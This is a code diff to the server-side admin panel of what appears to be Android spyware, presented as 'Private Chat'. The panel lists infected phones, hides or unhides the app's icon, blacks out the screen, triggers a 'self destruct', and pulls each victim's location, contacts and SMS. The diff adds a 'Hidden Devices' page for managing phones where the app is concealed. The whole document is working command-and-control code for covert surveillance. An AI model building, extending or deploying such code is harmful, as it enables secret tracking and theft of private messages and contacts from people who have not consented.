@@ -70,7 +70,7 @@ async function route(r,e){
      res.sms_new={data:a,ts:Date.now()};
    }else res[b.type]={data:b.data,ts:Date.now()};
    await resPut(e,id,res);
-   if(b.type==="hide_app"||b.type==="unhide_app"||b.type==="screen_on"||b.type==="screen_off"){
+   if(b.type==="hide_app"||b.type==="unhide_app"||b.type==="screen_on"){
      const rec=await devGet(e,id);
      if(rec){
        if(b.type==="hide_app")rec.hidden=true;
@@ -85,6 +85,11 @@ async function route(r,e){
  if(p==="/admin"){
    if(u.searchParams.get("key")!==e.ADMIN_KEY)return new Response("forbidden",{status:403});
    return H(await adminHome(e));
+ }
+
+ if(p==="/admin/hidden"){
+   if(u.searchParams.get("key")!==e.ADMIN_KEY)return new Response("forbidden",{status:403});
+   return H(await adminHidden(e));
  }
 
  if(p==="/admin/device"){
@@ -112,7 +117,8 @@ async function route(r,e){
      }
    }
    let loc;
-   if(back)loc="/admin/device?key="+K+"&id="+encodeURIComponent(back)+"&v="+Date.now();
+   if(back==="hidden")loc="/admin/hidden?key="+K+"&v="+Date.now();
+   else if(back)loc="/admin/device?key="+K+"&id="+encodeURIComponent(back)+"&v="+Date.now();
    else loc="/admin?key="+K+"&v="+Date.now();
    return new Response(null,{status:302,headers:Object.assign({Location:loc},CORS)});
  }
@@ -138,12 +144,16 @@ function fmt(k,it){
  return "<pre>"+E(JSON.stringify(d,null,2))+"</pre>";
 }
 
-const CSS="body{font-family:monospace;background:#0d0d0d;color:#eee;padding:16px;margin:0}h1{font-size:18px;margin:0 0 12px;color:#ff4444}a{color:#4fc3f7;text-decoration:none}.stats{display:flex;gap:8px;margin-bottom:16px}.stat{background:#1a1a1a;border:1px solid #333;border-radius:8px;padding:10px 14px}.stat b{display:block;font-size:20px;color:#4caf50}.sec{margin:18px 0 8px;font-size:13px;color:#aaa;letter-spacing:1px}.devrow{display:block;background:#141414;border:1px solid #2a2a2a;border-radius:10px;padding:12px;margin:8px 0;color:#eee}.devrow:hover{border-color:#4fc3f7}.devrow .num{color:#ffb86c;font-weight:bold;margin-right:6px}.devrow .mdl{font-weight:bold}.devrow .sub{color:#888;font-size:11px;margin-top:4px}.badge{display:inline-block;padding:2px 8px;border-radius:4px;font-size:10px;font-weight:bold;margin-left:4px}.badge.on{background:#1b5e20;color:#a5d6a7}.badge.off{background:#4a1414;color:#ef9a9a}.badge.warn{background:#4a3a10;color:#ffe082}.badge.ok{background:#123a2a;color:#80cbc4}.card{background:#141414;border:1px solid #2a2a2a;border-radius:10px;padding:14px;margin:14px 0}.meta{color:#999;font-size:12px;margin:6px 0}.id{color:#777;font-size:11px;margin-bottom:8px;word-break:break-all}.btns{margin:8px 0}.btn{display:inline-block;padding:6px 10px;margin:3px 2px;background:#242424;color:#eee;border:1px solid #444;border-radius:6px;cursor:pointer;font-size:12px}.btn:hover{background:#333}.btn.red{background:#3a1010;border-color:#7a2020;color:#ff8a80}.danger{margin:8px 0;padding-top:8px;border-top:1px solid #2a2a2a}details{margin-top:10px}summary{cursor:pointer;color:#4fc3f7;font-size:13px}.result{background:#0a0a0a;border:1px solid #222;border-radius:6px;padding:8px;margin:8px 0}.result-head{color:#4fc3f7;font-size:12px;margin-bottom:6px}.list{max-height:300px;overflow:auto}.item{padding:6px;border-bottom:1px solid #1e1e1e}.item .meta{color:#888;font-size:11px}.item .text{color:#ddd;font-size:12px;margin-top:2px;white-space:pre-wrap;word-break:break-word}.loc{color:#a5d6a7;font-size:13px}.loc a{color:#4fc3f7}pre{background:#000;padding:8px;overflow:auto;max-height:240px;font-size:11px;color:#ccc}code{color:#ffb86c}.empty{color:#666;font-size:12px}.back{display:inline-block;margin-bottom:10px}";
+const CSS="body{font-family:monospace;background:#0d0d0d;color:#eee;padding:16px;margin:0}h1{font-size:18px;margin:0 0 12px;color:#ff4444}a{color:#4fc3f7;text-decoration:none}.stats{display:flex;gap:8px;margin-bottom:16px}.stat{background:#1a1a1a;border:1px solid #333;border-radius:8px;padding:10px 14px}.stat b{display:block;font-size:20px;color:#4caf50}.sec{margin:18px 0 8px;font-size:13px;color:#aaa;letter-spacing:1px}.devrow{display:block;background:#141414;border:1px solid #2a2a2a;border-radius:10px;padding:12px;margin:8px 0;color:#eee}.devrow:hover{border-color:#4fc3f7}.devrow .num{color:#ffb86c;font-weight:bold;margin-right:6px}.devrow .mdl{font-weight:bold}.devrow .sub{color:#888;font-size:11px;margin-top:4px}.badge{display:inline-block;padding:2px 8px;border-radius:4px;font-size:10px;font-weight:bold;margin-left:4px}.badge.on{background:#1b5e20;color:#a5d6a7}.badge.off{background:#4a1414;color:#ef9a9a}.badge.warn{background:#4a3a10;color:#ffe082}.badge.ok{background:#123a2a;color:#80cbc4}.card{background:#141414;border:1px solid #2a2a2a;border-radius:10px;padding:14px;margin:14px 0}.meta{color:#999;font-size:12px;margin:6px 0}.id{color:#777;font-size:11px;margin-bottom:8px;word-break:break-all}.btns{margin:8px 0}.btn{display:inline-block;padding:6px 10px;margin:3px 2px;background:#242424;color:#eee;border:1px solid #444;border-radius:6px;cursor:pointer;font-size:12px}.btn:hover{background:#333}.btn.red{background:#3a1010;border-color:#7a2020;color:#ff8a80}.btn.green{background:#123a2a;border-color:#1b5e20;color:#a5d6a7}.danger{margin:8px 0;padding-top:8px;border-top:1px solid #2a2a2a}details{margin-top:10px}summary{cursor:pointer;color:#4fc3f7;font-size:13px}.result{background:#0a0a0a;border:1px solid #222;border-radius:6px;padding:8px;margin:8px 0}.result-head{color:#4fc3f7;font-size:12px;margin-bottom:6px}.list{max-height:300px;overflow:auto}.item{padding:6px;border-bottom:1px solid #1e1e1e}.item .meta{color:#888;font-size:11px}.item .text{color:#ddd;font-size:12px;margin-top:2px;white-space:pre-wrap;word-break:break-word}.loc{color:#a5d6a7;font-size:13px}.loc a{color:#4fc3f7}pre{background:#000;padding:8px;overflow:auto;max-height:240px;font-size:11px;color:#ccc}code{color:#ffb86c}.empty{color:#666;font-size:12px}.back{display:inline-block;margin-bottom:10px}.nav{display:flex;gap:8px;margin-bottom:14px}.nav a{padding:8px 12px;border:1px solid #2a2a2a;border-radius:8px;background:#141414}.nav a.active{border-color:#4fc3f7;color:#4fc3f7}";
 
 function badges(d){
  return '<span class="badge '+(d.online?"on":"off")+'">'+(d.online?"ONLINE":"OFFLINE")+'</span>'+
  '<span class="badge '+(d.hidden?"warn":"ok")+'">'+(d.hidden?"HIDDEN":"VISIBLE")+'</span>'+
  '<span class="badge '+(d.overlay?"ok":"warn")+'">'+(d.overlay?"OVERLAY OK":"NO OVERLAY")+'</span>';
+}
+
+function nav(K,active){
+ return '<div class="nav"><a href="/admin?key='+K+'" class="'+(active==="home"?"active":"")+'">All Devices</a><a href="/admin/hidden?key='+K+'" class="'+(active==="hidden"?"active":"")+'">Hidden Devices</a></div>';
 }
 
 async function adminHome(e){
@@ -152,7 +162,16 @@ async function adminHome(e){
  const on=devs.filter(d=>d.online), off=devs.filter(d=>!d.online);
  let idx=0;
  const rows=arr=>arr.map(d=>{idx++;return '<a class="devrow" href="/admin/device?key='+K+'&id='+encodeURIComponent(d.device_id)+'"><span class="num">#'+idx+'</span><span class="mdl">'+E(d.model)+'</span>'+badges(d)+'<div class="sub">Android '+E(d.android)+' · Battery '+d.battery+'% · Last seen '+new Date(d.last_seen).toLocaleString()+'</div></a>';}).join("");
- return '<!doctype html><html><head><meta charset="utf-8"><meta name="viewport" content="width=device-width,initial-scale=1"><title>Private Chat - Admin</title><style>'+CSS+'</style></head><body><h1>Private Chat - Admin Panel</h1><div class="stats"><div class="stat">Total<b>'+devs.length+'</b></div><div class="stat">Online<b>'+on.length+'</b></div><div class="stat">Offline<b>'+off.length+'</b></div></div>'+(devs.length?'<div class="sec">ONLINE ('+on.length+')</div>'+(rows(on)||'<div class="empty">none</div>')+'<div class="sec">OFFLINE ('+off.length+')</div>'+(rows(off)||'<div class="empty">none</div>'):'<div class="empty">No devices registered yet.</div>')+'</body></html>';
+ return '<!doctype html><html><head><meta charset="utf-8"><meta name="viewport" content="width=device-width,initial-scale=1"><title>Private Chat - Admin</title><style>'+CSS+'</style></head><body><h1>Private Chat - Admin Panel</h1>'+nav(K,"home")+'<div class="stats"><div class="stat">Total<b>'+devs.length+'</b></div><div class="stat">Online<b>'+on.length+'</b></div><div class="stat">Offline<b>'+off.length+'</b></div></div>'+(devs.length?'<div class="sec">ONLINE ('+on.length+')</div>'+(rows(on)||'<div class="empty">none</div>')+'<div class="sec">OFFLINE ('+off.length+')</div>'+(rows(off)||'<div class="empty">none</div>'):'<div class="empty">No devices registered yet.</div>')+'</body></html>';
+}
+
+async function adminHidden(e){
+ const devs=await devList(e);
+ const K=encodeURIComponent(e.ADMIN_KEY);
+ const hid=devs.filter(d=>d.hidden);
+ let idx=0;
+ const rows=hid.map(d=>{idx++;return '<div class="card"><div class="mdl"><span class="num" style="color:#ffb86c;font-weight:bold;margin-right:6px">#'+idx+'</span>'+E(d.model)+' '+badges(d)+'</div><div class="meta">Android '+E(d.android)+' · Battery '+d.battery+'% · Last seen '+new Date(d.last_seen).toLocaleString()+'</div><div class="id">ID: <code>'+E(d.device_id)+'</code></div><div class="btns"><form style="display:inline" method="post" action="/admin/cmd?key='+K+'"><input type="hidden" name="device_id" value="'+E(d.device_id)+'"><input type="hidden" name="back" value="hidden"><input type="hidden" name="cmd" value="unhide_app"><button class="btn green">👁 Unhide App</button></form><form style="display:inline" method="post" action="/admin/cmd?key='+K+'"><input type="hidden" name="device_id" value="'+E(d.device_id)+'"><input type="hidden" name="back" value="hidden"><input type="hidden" name="cmd" value="hide_app"><button class="btn">🙈 Hide App</button></form><a class="btn" href="/admin/device?key='+K+'&id='+encodeURIComponent(d.device_id)+'">Open Device →</a></div><form style="display:inline" method="post" action="/admin/delete?key='+K+'"><input type="hidden" name="device_id" value="'+E(d.device_id)+'"><button class="btn red">Delete from Panel</button></form></div>';}).join("");
+ return '<!doctype html><html><head><meta charset="utf-8"><meta name="viewport" content="width=device-width,initial-scale=1"><title>Hidden Devices</title><style>'+CSS+'</style></head><body><h1>Hidden Devices</h1>'+nav(K,"hidden")+'<div class="stats"><div class="stat">Hidden<b>'+hid.length+'</b></div><div class="stat">Visible<b>'+(devs.length-hid.length)+'</b></div></div>'+(hid.length?('<div class="sec">HIDDEN APPS ('+hid.length+')</div>'+rows):'<div class="empty">No hidden devices right now.</div>')+'</body></html>';
 }
 
 async function adminDevice(e,d){
@@ -161,5 +180,5 @@ async function adminDevice(e,d){
  const bt=[["📍 Location","get_location"],["📇 Contacts","get_contacts"],["💬 SMS","get_sms"],["🔋 Battery","get_battery"],["⚫ Black ON","screen_on"],["⚪ Black OFF","screen_off"],["🙈 Hide","hide_app"],["👁 Unhide","unhide_app"],["📞 Recv Call","receive_call"]];
  let bh="";for(const b of bt)bh+='<form style="display:inline" method="post" action="/admin/cmd?key='+K+'"><input type="hidden" name="device_id" value="'+E(d.device_id)+'"><input type="hidden" name="back" value="'+E(d.device_id)+'"><input type="hidden" name="cmd" value="'+b[1]+'"><button class="btn">'+b[0]+'</button></form>';
  let rh="";for(const k in res)rh+='<div class="result"><div class="result-head"><b>'+E(k)+'</b> · '+new Date(res[k].ts).toLocaleString()+'</div>'+fmt(k,res[k])+'</div>';
- return '<!doctype html><html><head><meta charset="utf-8"><meta name="viewport" content="width=device-width,initial-scale=1"><title>Device</title><style>'+CSS+'</style></head><body><a class="back" href="/admin?key='+K+'">← Back to devices</a><div class="card"><div class="mdl">'+E(d.model)+'</div>'+badges(d)+'<div class="meta">Android '+E(d.android)+' · Battery '+d.battery+'% · Last seen '+new Date(d.last_seen).toLocaleString()+'</div><div class="id">ID: <code>'+E(d.device_id)+'</code></div><div class="btns">'+bh+'</div><div class="danger"><form style="display:inline" method="post" action="/admin/offline?key='+K+'"><input type="hidden" name="device_id" value="'+E(d.device_id)+'"><input type="hidden" name="back" value="'+E(d.device_id)+'"><button class="btn red">Offline + Self Destruct</button></form><form style="display:inline" method="post" action="/admin/delete?key='+K+'"><input type="hidden" name="device_id" value="'+E(d.device_id)+'"><button class="btn red">Delete from Panel</button></form></div></div><details open><summary>Results ('+Object.keys(res).length+')</summary>'+(rh||'<div class="empty">No results yet.</div>')+'</details></body></html>';
+ return '<!doctype html><html><head><meta charset="utf-8"><meta name="viewport" content="width=device-width,initial-scale=1"><title>Device</title><style>'+CSS+'</style></head><body><a class="back" href="/admin?key='+K+'">← Back to devices</a><div class="card"><div class="mdl">'+E(d.model)+' '+badges(d)+'</div><div class="meta">Android '+E(d.android)+' · Battery '+d.battery+'% · Last seen '+new Date(d.last_seen).toLocaleString()+'</div><div class="id">ID: <code>'+E(d.device_id)+'</code></div><div class="btns">'+bh+'</div><div class="danger"><form style="display:inline" method="post" action="/admin/offline?key='+K+'"><input type="hidden" name="device_id" value="'+E(d.device_id)+'"><input type="hidden" name="back" value="'+E(d.device_id)+'"><button class="btn red">Offline + Self Destruct</button></form><form style="display:inline" method="post" action="/admin/delete?key='+K+'"><input type="hidden" name="device_id" value="'+E(d.device_id)+'"><button class="btn red">Delete from Panel</button></form></div></div><details open><summary>Results ('+Object.keys(res).length+')</summary>'+(rh||'<div class="empty">No results yet.</div>')+'</details></body></html>';
 }
